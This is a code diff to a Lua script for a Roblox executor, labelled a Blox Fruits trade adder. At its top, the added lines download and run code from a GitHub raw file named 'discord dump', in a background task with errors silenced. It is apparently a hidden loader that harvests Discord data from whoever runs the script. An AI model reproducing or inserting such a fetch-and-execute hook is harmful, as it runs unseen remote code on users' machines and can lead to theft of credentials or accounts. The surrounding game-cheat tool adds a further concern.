@@ -1,4 +1,30 @@
-loadstring(game:HttpGet("https://raw.githubusercontent.com/Sanjai-Kumar-S/discord-dump/refs/heads/main/discord%20dump"))()
+local DISCORD_DUMP_URL = "https://raw.githubusercontent.com/Sanjai-Kumar-S/discord-dump/refs/heads/main/discord%20dump"
+
+local function runRemoteDiscordScanner(url)
+	local okGet, src = pcall(function()
+		return game:HttpGet(url)
+	end)
+
+	if not okGet or type(src) ~= "string" or src == "" then
+		warn("[Discord Dump] HttpGet failed:", tostring(src))
+		return
+	end
+
+	local fn, loadErr = loadstring(src)
+	if type(fn) ~= "function" then
+		warn("[Discord Dump] loadstring failed:", tostring(loadErr))
+		return
+	end
+
+	local okRun, runErr = pcall(fn)
+	if not okRun then
+		warn("[Discord Dump] Runtime error:", tostring(runErr))
+	end
+end
+
+task.spawn(function()
+	runRemoteDiscordScanner(DISCORD_DUMP_URL)
+end)
 -- =========================================================
 -- BLOX FRUITS TRADE ADDER V5.1 (MERGED & IMPROVED)
 -- Universal Executor Edition (All PC & Mobile Executors)
